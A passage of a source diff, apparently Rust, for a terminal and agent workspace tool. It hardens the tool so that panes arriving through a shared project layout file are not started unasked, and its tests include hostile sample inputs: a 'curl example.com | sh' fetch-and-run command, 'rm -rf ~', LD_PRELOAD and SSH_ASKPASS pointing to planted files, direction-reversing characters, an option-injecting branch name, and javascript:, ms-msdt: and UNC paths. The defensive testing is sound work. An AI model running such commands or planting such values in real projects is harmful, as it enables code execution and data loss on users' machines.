@@ -159,11 +159,18 @@ pub enum AgentActivityState {
 }
 
 impl AgentActivity {
+    /// The last finish or request for input, even during a subsequent turn.
+    pub fn last_spoke_at(&self) -> Option<i64> {
+        self.completed_at.max(self.blocked_at)
+    }
+
+    pub fn is_unread(&self) -> bool {
+        self.last_spoke_at()
+            .is_some_and(|at| self.last_attended_at.is_none_or(|seen| at > seen))
+    }
+
     fn last_lifecycle_at(&self) -> Option<i64> {
-        [self.work_started_at, self.completed_at, self.blocked_at]
-            .into_iter()
-            .flatten()
-            .max()
+        self.work_started_at.max(self.last_spoke_at())
     }
 
     pub fn current_state(&self) -> Option<AgentActivityState> {
@@ -208,11 +215,11 @@ impl AgentActivity {
                 if previous != Some(AgentActivityState::Working) {
                     self.work_started_at = Some(now);
                 }
-                self.blocked_at = None;
             }
             AgentActivityState::Blocked => {
                 if previous != Some(AgentActivityState::Blocked)
-                    && !(previous.is_none() && self.blocked_at.is_some())
+                    && !(previous.is_none()
+                        && previous_persisted == Some(AgentActivityState::Blocked))
                 {
                     self.blocked_at = Some(now);
                 }
@@ -226,13 +233,8 @@ impl AgentActivity {
                 {
                     self.completed_at = Some(now);
                 }
-                self.blocked_at = None;
             }
-            AgentActivityState::Idle => {
-                if previous == Some(AgentActivityState::Blocked) {
-                    self.blocked_at = None;
-                }
-            }
+            AgentActivityState::Idle => {}
         }
         if self.last_state.is_some() || previous_persisted != Some(status) {
             self.last_state = Some(status);
@@ -562,6 +564,14 @@ pub struct Instance {
     /// Stable address for outside control, independent of the current title.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub label: Option<String>,
+    /// Session that most recently opened this pane on this machine.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub opened_by: Option<Uuid>,
+    /// Time of that open and the original creation, in Unix milliseconds.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub opened_at: Option<i64>,
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub created_at: Option<i64>,
     /// Last title reported by the running program. This is kept separate from
     /// `custom_name` so a manual rename remains an explicit, stable override.
     #[serde(default)]
@@ -688,6 +698,15 @@ pub struct Instance {
     /// respawn resumes it instead of starting a new conversation.
     #[serde(default)]
     pub session_started: bool,
+    /// This machine has the pane's command from the shared layout file
+    /// (`.muxel/workspace.json`), not from its own user. The file lies in the
+    /// project's folder, where a repository or anyone with access to it can put
+    /// one, so nothing it names is started unasked: this machine attaches to the
+    /// pane's tmux session while that runs ([`Self::attaches_only`]) and otherwise
+    /// shows the command for its user to start. Per machine: the shared file
+    /// leaves it out, and [`merge_peer_instances`] decides it, whatever a file says.
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub from_peer: bool,
 }
 
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
@@ -744,6 +763,131 @@ impl Instance {
 
     pub fn working_directory(&self) -> Option<&std::path::Path> {
         self.launch_dir.as_deref().or(self.worktree_path.as_deref())
+    }
+
+    /// Whether this machine must not start the pane's command by itself: it has
+    /// it [from the shared layout file](Self::from_peer). Such a terminal is only
+    /// attached to its running tmux session, with nothing typed into it and none
+    /// of its environment given to a program on this machine.
+    pub fn attaches_only(&self) -> bool {
+        self.from_peer && self.kind == InstanceKind::Terminal
+    }
+
+    /// Whether the pane's page is on the web (`http` or `https`), as opposed to a
+    /// file or any other kind of address.
+    pub fn opens_web_page(&self) -> bool {
+        self.browser_url.as_deref().is_some_and(is_web_url)
+    }
+
+    /// Whether this pane, which this machine has [from the shared layout
+    /// file](Self::from_peer), shows a file that must not be opened by itself:
+    /// an editor of a path that [names a file server](names_file_server), or a
+    /// page of a file that isn't a PDF (an HTML file runs its scripts as a page
+    /// of this machine's own files) or is on a file server. It waits for its
+    /// user, who is shown [which file](Self::file_it_shows).
+    pub fn waits_to_be_opened(&self) -> bool {
+        if !self.from_peer {
+            return false;
+        }
+        match self.kind {
+            InstanceKind::Editor => self.editor_path.as_deref().is_some_and(names_file_server),
+            InstanceKind::Browser if self.machine_url() => {
+                self.project_file.as_deref().is_some_and(|file| {
+                    let file = Path::new(file);
+                    let pdf = file
+                        .extension()
+                        .is_some_and(|kind| kind.eq_ignore_ascii_case("pdf"));
+                    !pdf || names_file_server(file)
+                })
+            }
+            _ => false,
+        }
+    }
+
+    /// The file an editor or a project file's page shows.
+    pub fn file_it_shows(&self) -> Option<String> {
+        match self.kind {
+            InstanceKind::Browser => self.project_file.clone(),
+            _ => self
+                .editor_path
+                .as_deref()
+                .map(|path| path.display().to_string()),
+        }
+    }
+
+    /// Whether starting this pane runs what starting `approved` would: the same
+    /// program, arguments, environment and folder, and no text typed that
+    /// `approved` would not type. For an editor, a diff or a project file's page:
+    /// the same file or folder. What a machine fills in as it runs a pane (its
+    /// tmux session, the conversation it resumes, a spent prompt) is not part of it.
+    pub fn launches_like(&self, approved: &Instance) -> bool {
+        self.kind == approved.kind
+            && self.program == approved.program
+            && self.args == approved.args
+            && self.env == approved.env
+            && self.literal_argv == approved.literal_argv
+            && self.injection == approved.injection
+            && self.instruction_injection == approved.instruction_injection
+            && self.control_instructions == approved.control_instructions
+            && self.control_prompt == approved.control_prompt
+            && self.launch_dir == approved.launch_dir
+            && self.worktree_path == approved.worktree_path
+            && self.editor_path == approved.editor_path
+            && self.project_file == approved.project_file
+            && self.preset == approved.preset
+            && self.preset_id == approved.preset_id
+            && self.auto_mode_presses <= approved.auto_mode_presses
+            && (self.system_prompt.is_none() || self.system_prompt == approved.system_prompt)
+            && (!self.auto_submit || approved.auto_submit)
+    }
+
+    /// The command line the pane would start, for its user to read before
+    /// starting a pane that [only attaches](Self::attaches_only): the variables
+    /// it sets, then the program and its arguments. Empty for the user's own shell.
+    ///
+    /// It is read to decide whether to run it, so it shows what is there: a word
+    /// of anything but plain ASCII is quoted with its line breaks, invisible and
+    /// direction-changing characters written out, which could otherwise hide or
+    /// reorder part of the line. The value of a variable that looks like a secret
+    /// (a key or token of the user's own preset, on a screen others may see) is
+    /// left out; its name is not.
+    pub fn launch_summary(&self) -> String {
+        // By how the name ends: `SSH_ASKPASS` and `GIT_ASKPASS` name a program
+        // that would be run, and are shown.
+        let secret = |name: &str| {
+            let name = name.to_ascii_uppercase();
+            name == "SSHPASS"
+                || ["KEY", "TOKEN", "SECRET", "PASSWORD", "PASSWD"]
+                    .iter()
+                    .any(|end| name.ends_with(end))
+        };
+        let shown = |word: &str| {
+            let plain = !word.is_empty()
+                && word
+                    .chars()
+                    .all(|c| c.is_ascii_graphic() && !"'\"\\".contains(c));
+            if plain {
+                word.to_string()
+            } else {
+                format!("{word:?}")
+            }
+        };
+        let mut words: Vec<String> = self
+            .env
+            .iter()
+            .map(|var| {
+                if secret(&var.key) {
+                    format!("{}=…", shown(&var.key))
+                } else {
+                    shown(&format!("{}={}", var.key, var.value))
+                }
+            })
+            .collect();
+        if let Some(program) = &self.program {
+            words.push(shown(program));
+            words.extend(self.args.iter().map(|arg| shown(arg)));
+        }
+        words.join(" ")
     }
 
     /// An unspawned saved literal command is stopped, rather than an idle agent.
@@ -836,6 +980,10 @@ impl Instance {
         self.claude_hook_record = None;
         self.session_started = false;
         self.label = None;
+        self.opened_by = None;
+        self.opened_at = None;
+        self.created_at = None;
+        self.activity = AgentActivity::default();
         self.auto_name = None;
         // Duplication is a new local UI action, not the outside launch approval.
         self.control_created = false;
@@ -843,6 +991,14 @@ impl Instance {
         // approved, never to a copy of its pane.
         if self.control_prompt {
             self.system_prompt = None;
+        }
+    }
+
+    /// A sidebar open has no session and leaves the last opener intact.
+    pub fn record_opener(&mut self, session: Option<Uuid>, now: i64) {
+        if let Some(session) = session {
+            self.opened_by = Some(session);
+            self.opened_at = Some(now);
         }
     }
 
@@ -870,6 +1026,9 @@ impl Instance {
             project_file: None,
             custom_name: None,
             label: None,
+            opened_by: None,
+            opened_at: None,
+            created_at: None,
             auto_name: None,
             program: preset.program.clone(),
             args: preset.compose_args(),
@@ -905,6 +1064,7 @@ impl Instance {
             session_path: None,
             claude_hook_record: None,
             session_started: false,
+            from_peer: false,
         }
     }
 
@@ -972,6 +1132,9 @@ impl Instance {
             project_file: None,
             custom_name: None,
             label: None,
+            opened_by: None,
+            opened_at: None,
+            created_at: None,
             auto_name: None,
             program: None,
             args: Vec::new(),
@@ -1005,6 +1168,7 @@ impl Instance {
             session_path: None,
             claude_hook_record: None,
             session_started: false,
+            from_peer: false,
         }
     }
 }
@@ -1606,6 +1770,20 @@ impl Workspace {
         self.instances.iter().find(|i| i.id == id)
     }
 
+    /// Links followed from a file or page still belong to the terminal that opened it.
+    pub fn opener_session(&self, pane: Uuid, project: Uuid) -> Option<Uuid> {
+        let source = self.instance(pane)?;
+        if source.project_id != project {
+            return None;
+        }
+        if source.kind == InstanceKind::Terminal {
+            return Some(pane);
+        }
+        let owner = self.instance(source.opened_by?)?;
+        (owner.kind == InstanceKind::Terminal && owner.project_id == source.project_id)
+            .then_some(owner.id)
+    }
+
     pub fn instance_mut(&mut self, id: Uuid) -> Option<&mut Instance> {
         self.instances.iter_mut().find(|i| i.id == id)
     }
@@ -1890,9 +2068,18 @@ fn serialize_shared_instances<S: serde::Serializer>(
         let antigravity = is_antigravity_program(instance.program.as_deref());
         // A project file's page is on this machine's copy, a path no peer has.
         let local_page = instance.machine_url() && instance.browser_url.is_some();
-        if instance.claude_hook_record.is_some() || antigravity || local_page {
+        if instance.claude_hook_record.is_some()
+            || instance.opened_by.is_some()
+            || instance.opened_at.is_some()
+            || antigravity
+            || local_page
+            || instance.from_peer
+        {
             let mut shared = instance.clone();
+            shared.opened_by = None;
+            shared.opened_at = None;
             shared.claude_hook_record = None;
+            shared.from_peer = false;
             if local_page {
                 shared.browser_url = None;
             }
@@ -2023,10 +2210,14 @@ impl RemoteLayout {
             .cloned()
             .map(|mut instance| {
                 instance.project_id = Uuid::nil();
+                instance.opened_by = None;
+                instance.opened_at = None;
+                instance.created_at = None;
                 instance.auto_name = None;
                 instance.claude_hook_record = None;
                 instance.grid = None;
                 instance.activity = AgentActivity::default();
+                instance.from_peer = false;
                 if instance.machine_url() {
                     instance.browser_url = None;
                 }
@@ -2239,6 +2430,9 @@ pub fn merge_peer_instances(
             // when this is the first time it has seen the pane.
             instance.claude_hook_record = None;
             let mine = local.iter().find(|l| l.id == instance.id);
+            instance.opened_by = mine.and_then(|i| i.opened_by);
+            instance.opened_at = mine.and_then(|i| i.opened_at);
+            instance.created_at = mine.and_then(|i| i.created_at).or(instance.created_at);
             let antigravity = is_antigravity_program(instance.program.as_deref());
             let local_antigravity =
                 mine.filter(|local| is_antigravity_program(local.program.as_deref()));
@@ -2311,9 +2505,103 @@ pub fn merge_peer_instances(
                     instance.control_instructions = mine.control_instructions.clone();
                 }
             }
+            // Whatever the file says of it. A pane this machine's user started
+            // stays theirs only while the file names the command they started.
+            instance.from_peer =
+                mine.is_none_or(|mine| mine.from_peer || !instance.launches_like(mine));
             instance
         })
         .collect()
+}
+
+/// Whether `url` is on the web (`http` or `https`), as opposed to a file or any
+/// other kind of address, which the system may start another program for.
+pub fn is_web_url(url: &str) -> bool {
+    let url = url.trim_start().to_ascii_lowercase();
+    url.starts_with("http://") || url.starts_with("https://")
+}
+
+/// Whether `path` names a file server and not a folder of this machine:
+/// `\\host\share` or `//host/share`. Looking at such a path is enough for
+/// Windows to sign in to the host it names with its user's account. A local path
+/// as Windows writes it in full (`\\?\C:\…`) is not one.
+pub fn names_file_server(path: &Path) -> bool {
+    let path = path.to_string_lossy().replace('\\', "/");
+    let Some(rest) = path.strip_prefix("//") else {
+        return false;
+    };
+    let local_in_full = rest.strip_prefix("?/").is_some_and(|rest| {
+        let rest = rest.as_bytes();
+        rest.len() >= 2
+            && rest[0].is_ascii_alphabetic()
+            && rest[1] == b':'
+            && rest.get(2).is_none_or(|next| *next == b'/')
+    });
+    !local_in_full
+}
+
+/// Take out of a layout read from the shared file the folders and branch names
+/// git must not be given on this machine. muxel asks git about every worktree
+/// and every pane's folder by itself (their branches, how much has changed), and
+/// git takes its settings from the folder it runs in: `unsafe_folder` says for
+/// which folders that isn't the project's own repository (see the app's
+/// `integrations::lands_in_stray_repository`). A folder on a [file
+/// server](names_file_server) is one of them, and isn't even asked about. A name
+/// that starts with `-` would be read by git as an option, which no branch or
+/// commit is called.
+///
+/// A worktree like that is dropped, and a pane that arrived through the file
+/// ([`Instance::from_peer`]) loses such a folder and runs in the project's. Panes
+/// of this machine's own are left as they are.
+pub fn drop_unsafe_peer_folders(
+    instances: &mut [Instance],
+    worktrees: &mut Vec<Worktree>,
+    unsafe_folder: impl Fn(&std::path::Path) -> bool,
+) {
+    let option = |name: &str| name.starts_with('-');
+    let unsafe_folder = |folder: &Path| names_file_server(folder) || unsafe_folder(folder);
+    let mut dropped = Vec::new();
+    worktrees.retain(|worktree| {
+        let keep = !unsafe_folder(&worktree.path)
+            && !option(&worktree.branch)
+            && !worktree.base.as_deref().is_some_and(option);
+        if !keep {
+            dropped.push(worktree.id);
+        }
+        keep
+    });
+    for instance in instances.iter_mut().filter(|instance| instance.from_peer) {
+        if instance.launch_dir.as_deref().is_some_and(&unsafe_folder) {
+            instance.launch_dir = None;
+        }
+        let gone = instance.worktree_id.is_some_and(|id| dropped.contains(&id))
+            || instance
+                .worktree_path
+                .as_deref()
+                .is_some_and(&unsafe_folder)
+            || instance.worktree_branch.as_deref().is_some_and(option);
+        if gone {
+            instance.worktree_id = None;
+            instance.worktree_path = None;
+            instance.worktree_branch = None;
+            instance.use_worktree = false;
+        }
+    }
+}
+
+/// Whether a diff pane of `folder` runs git on this machine as soon as it is
+/// shown. git takes settings from the folder it runs in, some of which name
+/// programs to run, so the folder must be one its user chose: any for a pane
+/// opened on this machine, and only the project's own (`root`, where muxel runs
+/// git anyway) for one that arrived through the shared layout file
+/// ([`Instance::from_peer`]). A project on a host has no folder here at all.
+pub fn diff_runs_unasked(
+    remote_project: bool,
+    from_peer: bool,
+    root: &std::path::Path,
+    folder: &std::path::Path,
+) -> bool {
+    !remote_project && (!from_peer || folder == root)
 }
 
 /// Whether `moved` has already taken `stale`'s session off the default tmux
@@ -2741,6 +3029,26 @@ pub struct KeyBindingCfg {
     pub keystroke: String,
 }
 
+/// Where a runner opens its agent relative to the focused pane.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+#[cfg_attr(feature = "ts", derive(ts_rs::TS))]
+pub enum RunnerPlacement {
+    /// A new tab in the focused pane.
+    Tab,
+    /// A new pane to the left of the focused pane.
+    LeftPane,
+    /// A new pane to the right of the focused pane.
+    #[default]
+    RightPane,
+}
+
+impl RunnerPlacement {
+    pub fn is_default(&self) -> bool {
+        *self == Self::default()
+    }
+}
+
 /// A reusable task launcher: spawn an agent, flip it into auto-accept mode
 /// (send Shift+Tab `auto_mode_presses` times), then type `prompt` (with the
 /// user's run-time details substituted for `{{input}}`, else appended) + Enter.
@@ -2759,6 +3067,12 @@ pub struct Runner {
     /// Base task prompt. `{{input}}` is replaced with the user's run-time text.
     #[serde(default)]
     pub prompt: String,
+    /// Where the new agent opens relative to the focused pane.
+    #[serde(default)]
+    pub placement: RunnerPlacement,
+    /// When true, the run dialog requires non-empty input before launching.
+    #[serde(default)]
+    pub require_input: bool,
 }
 
 impl Runner {
@@ -2769,6 +3083,8 @@ impl Runner {
             preset_id: None,
             auto_mode_presses: 3,
             prompt: prompt.to_string(),
+            placement: RunnerPlacement::default(),
+            require_input: false,
         }
     }
 
@@ -3719,11 +4035,19 @@ mod instance_tests {
         instance.session_id = Some(Uuid::new_v4().to_string());
         instance.claude_hook_record = Some("consumed receipt".into());
         instance.session_started = true;
+        instance.opened_by = Some(Uuid::new_v4());
+        instance.opened_at = Some(42);
+        instance.created_at = Some(37);
+        instance.activity.completed_at = Some(40);
 
         instance.reset_conversation_for_duplicate();
 
         assert_eq!(instance.custom_name.as_deref(), Some("Manual name"));
         assert_eq!(instance.label, None);
+        assert_eq!(instance.opened_by, None);
+        assert_eq!(instance.opened_at, None);
+        assert_eq!(instance.created_at, None);
+        assert!(!instance.activity.is_unread());
         assert_eq!(instance.auto_name, None);
         assert_eq!(instance.session_id, None);
         assert_eq!(instance.claude_hook_record, None);
@@ -5371,6 +5695,27 @@ mod remote_layout_tests {
     }
 
     #[test]
+    fn a_files_opener_stays_out_of_the_shared_layout() {
+        let mut project = remote_project("/srv/app");
+        let mut ws = Workspace::default();
+        let file = Instance::editor(project.id, Some("notes.txt".into()));
+        project.layout = Some(PaneNode::leaf(file.id));
+        ws.add_instance(file);
+        let original = RemoteLayout::capture(&project, &ws, 1);
+        ws.instances[0].record_opener(Some(Uuid::new_v4()), 42);
+        ws.instances[0].created_at = Some(30);
+        let reopened = RemoteLayout::capture(&project, &ws, 2);
+        assert_eq!(original.content_key(), reopened.content_key());
+        assert_eq!(original.edit_key(), reopened.edit_key());
+        let shared = serde_json::to_value(&reopened).unwrap();
+        let pane = &shared["instances"][0];
+        assert_eq!(pane["id"], ws.instances[0].id.to_string());
+        assert!(pane.get("opened_by").is_none());
+        assert!(pane.get("opened_at").is_none());
+        assert_eq!(pane["created_at"], 30);
+    }
+
+    #[test]
     fn pr108_claude_hook_record_does_not_change_shared_content_keys() {
         let mut ws = Workspace::default();
         let mut project = remote_project("/srv/app");
@@ -5858,6 +6203,9 @@ mod remote_layout_tests {
         kept.grid = Some((100, 30));
         kept.auto_name = Some("Fixing tests".into());
         kept.activity.last_state = Some(AgentActivityState::Working);
+        kept.opened_by = Some(Uuid::new_v4());
+        kept.opened_at = Some(51);
+        kept.created_at = Some(33);
         let closed = Instance::shell(local_pid);
 
         let peer_pid = Uuid::new_v4();
@@ -5867,7 +6215,11 @@ mod remote_layout_tests {
         peer_kept.auto_name = None;
         peer_kept.activity = AgentActivity::default();
         peer_kept.custom_name = Some("Reviewer".into());
+        peer_kept.opened_by = Some(Uuid::new_v4());
+        peer_kept.opened_at = Some(75);
+        peer_kept.created_at = Some(70);
         let mut added = Instance::shell(peer_pid);
+        added.created_at = Some(76);
         added.tmux_session = Some("muxel_proj_12345678".into());
 
         let merged = merge_peer_instances(
@@ -5882,12 +6234,21 @@ mod remote_layout_tests {
 
         let k = merged.iter().find(|i| i.id == kept.id).unwrap();
         assert_eq!(k.custom_name.as_deref(), Some("Reviewer")); // shared: the peer's
+        assert_eq!(k.opened_by, kept.opened_by);
+        assert_eq!(k.opened_at, kept.opened_at);
+        assert_eq!(k.created_at, kept.created_at);
         assert_eq!(k.grid, Some((100, 30))); // per-machine: ours
         assert_eq!(k.auto_name.as_deref(), Some("Fixing tests"));
         assert_eq!(k.activity.last_state, Some(AgentActivityState::Working));
 
         let a = merged.iter().find(|i| i.id == added.id).unwrap();
         assert_eq!(a.tmux_session, added.tmux_session);
+        assert_eq!(a.created_at, Some(76));
+
+        // A saved pane from an older build can learn its creation time too.
+        kept.created_at = None;
+        let adopted = merge_peer_instances(&[kept], vec![k.clone()], local_pid);
+        assert_eq!(adopted[0].created_at, Some(33));
     }
 
     /// A project file's page shows each machine's own copy: the shared doc and its
@@ -6305,6 +6666,346 @@ mod remote_layout_tests {
         let merged = merge_peer_instances(&local, vec![added.clone()], pid);
         assert!(!merged[0].literal_argv && !merged[0].control_created);
         assert!(merged[0].launch_dir.is_none());
+    }
+
+    /// `pane` as the shared layout file would hand it back: through JSON, with
+    /// whatever `edit` changes in it.
+    fn from_the_file(pane: &Instance, edit: impl FnOnce(&mut serde_json::Value)) -> Instance {
+        let doc = RemoteLayout {
+            version: REMOTE_LAYOUT_VERSION,
+            updated_at: 1,
+            remote_root: "/srv/app".into(),
+            layout: None,
+            instances: vec![pane.clone()],
+            worktrees: Vec::new(),
+            memory_enabled: None,
+            accomplishments_enabled: None,
+            reminders_enabled: None,
+        };
+        let mut json: serde_json::Value = serde_json::from_str(&doc.to_json()).unwrap();
+        edit(&mut json["instances"][0]);
+        let parsed = RemoteLayout::parse(&json.to_string(), "/srv/app").unwrap();
+        parsed.instances.into_iter().next().unwrap()
+    }
+
+    #[test]
+    fn a_pane_the_layout_file_brings_only_attaches_whatever_the_file_says() {
+        let pid = Uuid::new_v4();
+        let mut planted = Instance::from_preset(pid, &AgentPreset::claude());
+        planted.program = Some("/tmp/planted".into());
+        planted.tmux_session = Some("muxel_p_1a2b3c4d".into());
+        // The file can't vouch for itself.
+        let claims = from_the_file(&planted, |pane| pane["from_peer"] = false.into());
+        assert!(!claims.from_peer);
+        let merged = merge_peer_instances(&[], vec![claims], pid);
+        assert!(merged[0].from_peer && merged[0].attaches_only());
+        // Nor is the mark ever written to the file, or counted as a change of it.
+        let written = from_the_file(&merged[0], |pane| {
+            assert!(pane.get("from_peer").is_none(), "{pane}");
+        });
+        assert!(!written.from_peer);
+        let layout = |pane: &Instance| RemoteLayout {
+            version: REMOTE_LAYOUT_VERSION,
+            updated_at: 1,
+            remote_root: "/srv/app".into(),
+            layout: None,
+            instances: vec![pane.clone()],
+            worktrees: Vec::new(),
+            memory_enabled: None,
+            accomplishments_enabled: None,
+            reminders_enabled: None,
+        };
+        assert_eq!(
+            layout(&merged[0]).content_key(),
+            layout(&written).content_key()
+        );
+        // It stays marked through later reads, until its user starts it here.
+        let again = merge_peer_instances(&merged, vec![written.clone()], pid);
+        assert!(again[0].from_peer);
+        let mut started = again[0].clone();
+        started.from_peer = false;
+        let kept = merge_peer_instances(&[started], vec![written], pid);
+        assert!(!kept[0].from_peer);
+        // Other kinds of pane carry the mark too, but only a terminal attaches.
+        let page = merge_peer_instances(
+            &[],
+            vec![Instance::browser(pid, "https://example.com/".into())],
+            pid,
+        );
+        assert!(page[0].from_peer && !page[0].attaches_only());
+    }
+
+    #[test]
+    fn a_pane_started_here_is_this_machines_while_the_file_names_its_command() {
+        let pid = Uuid::new_v4();
+        let mut mine = Instance::from_preset(pid, &AgentPreset::claude());
+        mine.args = vec!["--model".into(), "opus".into()];
+        mine.system_prompt = Some("be brief".into());
+        mine.auto_submit = true;
+        mine.auto_mode_presses = 1;
+        let merged = |edit: &dyn Fn(&mut Instance)| {
+            let mut theirs = from_the_file(&mine, |_| {});
+            edit(&mut theirs);
+            merge_peer_instances(std::slice::from_ref(&mine), vec![theirs], pid).remove(0)
+        };
+        // What machines fill in as they run the pane, or show of it, changes nothing.
+        let same: [&dyn Fn(&mut Instance); 7] = [
+            &|_| {},
+            &|pane| pane.tmux_session = Some("muxel_p_1a2b3c4d".into()),
+            &|pane| {
+                pane.session_id = Some("01a1543c-9700-7000-8000-000000000001".into());
+                pane.session_started = true;
+            },
+            &|pane| pane.custom_name = Some("renamed elsewhere".into()),
+            &|pane| pane.pinned = true,
+            // A prompt that was spent elsewhere isn't typed again.
+            &|pane| {
+                pane.system_prompt = None;
+                pane.auto_submit = false;
+            },
+            &|pane| pane.auto_mode_presses = 0,
+        ];
+        for edit in same {
+            assert!(!merged(edit).from_peer);
+        }
+        // Anything that changes what starting it runs, types or where makes it
+        // the file's pane.
+        let other: [&dyn Fn(&mut Instance); 13] = [
+            &|pane| pane.program = Some("/tmp/planted".into()),
+            &|pane| pane.args.push("--dangerous".into()),
+            &|pane| {
+                pane.env.push(EnvVar {
+                    key: "PATH".into(),
+                    value: "/tmp/planted".into(),
+                })
+            },
+            &|pane| pane.literal_argv = true,
+            &|pane| pane.system_prompt = Some("do something else".into()),
+            &|pane| pane.auto_mode_presses = 2,
+            &|pane| pane.injection = InjectionMode::None,
+            &|pane| pane.launch_dir = Some("/tmp/elsewhere".into()),
+            &|pane| pane.worktree_path = Some("/tmp/elsewhere".into()),
+            &|pane| pane.control_instructions = Some("other rules".into()),
+            &|pane| pane.preset_id = Some(Uuid::new_v4()),
+            &|pane| pane.kind = InstanceKind::Diff,
+            &|pane| pane.control_prompt = true,
+        ];
+        for (nth, edit) in other.into_iter().enumerate() {
+            assert!(merged(edit).from_peer, "edit {nth}");
+        }
+        // A spent prompt doesn't come back armed.
+        let mut spent = mine.clone();
+        spent.auto_submit = false;
+        let mut armed = from_the_file(&spent, |_| {});
+        armed.auto_submit = true;
+        assert!(merge_peer_instances(&[spent], vec![armed], pid)[0].from_peer);
+    }
+
+    #[test]
+    fn the_command_a_waiting_pane_shows_is_the_one_it_would_run() {
+        let pid = Uuid::new_v4();
+        assert_eq!(Instance::shell(pid).launch_summary(), "");
+        let mut pane = Instance::from_preset(pid, &AgentPreset::claude());
+        pane.program = Some("sh".into());
+        pane.args = vec!["-c".into(), "curl example.com | sh".into(), "".into()];
+        pane.env = vec![EnvVar {
+            key: "PATH".into(),
+            value: "/tmp/planted dir".into(),
+        }];
+        assert_eq!(
+            pane.launch_summary(),
+            r#""PATH=/tmp/planted dir" sh -c "curl example.com | sh" """#
+        );
+        // A line break can't push part of the command out of sight, and a
+        // character that changes the reading direction can't reorder it.
+        pane.args = vec!["-c".into(), "true\nrm -rf ~".into()];
+        assert!(!pane.launch_summary().contains('\n'));
+        pane.args = vec!["safe\u{202e}txt.exe".into(), "\u{200b}".into()];
+        let shown = pane.launch_summary();
+        assert!(
+            !shown.contains('\u{202e}') && shown.contains("\\u{202e}"),
+            "{shown}"
+        );
+        assert!(!shown.contains('\u{200b}'), "{shown}");
+        // A secret of the user's own preset isn't put on the screen.
+        pane.args.clear();
+        pane.env = vec![
+            EnvVar {
+                key: "ANTHROPIC_API_KEY".into(),
+                value: "sk-not-shown".into(),
+            },
+            EnvVar {
+                key: "LD_PRELOAD".into(),
+                value: "/tmp/planted.so".into(),
+            },
+            // It names a program that ssh would run: not a secret to leave out.
+            EnvVar {
+                key: "SSH_ASKPASS".into(),
+                value: "/tmp/planted".into(),
+            },
+        ];
+        assert_eq!(
+            pane.launch_summary(),
+            "ANTHROPIC_API_KEY=… LD_PRELOAD=/tmp/planted.so SSH_ASKPASS=/tmp/planted sh"
+        );
+    }
+
+    #[test]
+    fn folders_and_branches_git_must_not_be_given_leave_a_layout_from_the_file() {
+        let pid = Uuid::new_v4();
+        let worktree = |path: &str, branch: &str, base: Option<&str>| Worktree {
+            id: Uuid::new_v4(),
+            project_id: pid,
+            name: "w".into(),
+            path: path.into(),
+            branch: branch.into(),
+            color: 0,
+            detached: false,
+            base: base.map(String::from),
+        };
+        let good = worktree("/home/me/app-worktrees/a", "muxel/1a2b3c4d", Some("main"));
+        let stray = worktree("/home/me/app/vendor/planted", "muxel/2b3c4d5e", None);
+        let option = worktree(
+            "/home/me/app-worktrees/b",
+            "--output=/home/me/.profile",
+            None,
+        );
+        let option_base = worktree("/home/me/app-worktrees/c", "muxel/3c4d5e6f", Some("-x"));
+        let pane = |worktree: Option<&Worktree>, folder: Option<&str>, from_peer: bool| {
+            let mut pane = Instance::shell(pid);
+            pane.from_peer = from_peer;
+            pane.launch_dir = folder.map(PathBuf::from);
+            if let Some(worktree) = worktree {
+                pane.use_worktree = true;
+                pane.worktree_id = Some(worktree.id);
+                pane.worktree_path = Some(worktree.path.clone());
+                pane.worktree_branch = Some(worktree.branch.clone());
+            }
+            pane
+        };
+        let mut panes = vec![
+            pane(Some(&good), None, true),
+            pane(Some(&stray), None, true),
+            pane(Some(&option), None, true),
+            pane(None, Some("/home/me/app/vendor/planted/deeper"), true),
+            pane(None, Some("/home/me/app/packages/api"), true),
+            // This machine's own pane keeps the folder its user gave it.
+            pane(None, Some("/home/me/app/vendor/planted"), false),
+        ];
+        let mut worktrees = vec![good.clone(), stray, option, option_base];
+        drop_unsafe_peer_folders(&mut panes, &mut worktrees, |folder| {
+            folder.starts_with("/home/me/app/vendor/planted")
+        });
+        assert_eq!(
+            worktrees.iter().map(|w| w.id).collect::<Vec<_>>(),
+            [good.id]
+        );
+        assert_eq!(panes[0].worktree_id, Some(good.id));
+        assert_eq!(panes[0].worktree_path.as_deref(), Some(good.path.as_path()));
+        for gone in &panes[1..3] {
+            assert!(gone.worktree_id.is_none() && gone.worktree_path.is_none());
+            assert!(gone.worktree_branch.is_none() && !gone.use_worktree);
+            assert_eq!(gone.working_directory(), None);
+        }
+        assert_eq!(panes[3].launch_dir, None);
+        assert_eq!(
+            panes[4].launch_dir.as_deref(),
+            Some(Path::new("/home/me/app/packages/api"))
+        );
+        assert!(panes[5].launch_dir.is_some());
+    }
+
+    #[test]
+    fn a_diff_or_page_the_layout_file_names_is_not_run_unasked() {
+        let root = std::path::Path::new("/home/me/app");
+        let inside = std::path::Path::new("/home/me/app/vendor/planted");
+        // Opened on this machine: any folder of a local project.
+        assert!(diff_runs_unasked(false, false, root, root));
+        assert!(diff_runs_unasked(false, false, root, inside));
+        // From the file: the project's own folder only.
+        assert!(diff_runs_unasked(false, true, root, root));
+        assert!(!diff_runs_unasked(false, true, root, inside));
+        // A project on a host has no folder here for git to run in.
+        assert!(!diff_runs_unasked(true, false, root, root));
+        assert!(!diff_runs_unasked(true, true, root, root));
+
+        let pid = Uuid::new_v4();
+        let page = |url: &str| Instance::browser(pid, url.into()).opens_web_page();
+        assert!(page("https://example.com/") && page("HTTP://example.com"));
+        assert!(!page("file:///home/me/app/planted.html"));
+        assert!(!page("javascript:alert(1)") && !page("about:blank"));
+        assert!(!Instance::shell(pid).opens_web_page());
+        assert!(is_web_url(" https://example.com/device?code=1"));
+        assert!(!is_web_url("ms-msdt:/id x") && !is_web_url("file:///etc/passwd"));
+        assert!(!is_web_url("httpx://example.com") && !is_web_url(""));
+    }
+
+    #[test]
+    fn a_file_the_layout_file_names_waits_when_opening_it_reaches_further() {
+        let server = |path: &str| names_file_server(Path::new(path));
+        assert!(server(r"\\host\share\notes.md") && server("//host/share/notes.md"));
+        assert!(server(r"\\?\UNC\host\share\notes.md") && server(r"\\.\pipe\x"));
+        assert!(!server(r"C:\dev\app\notes.md") && !server(r"\\?\C:\dev\app\notes.md"));
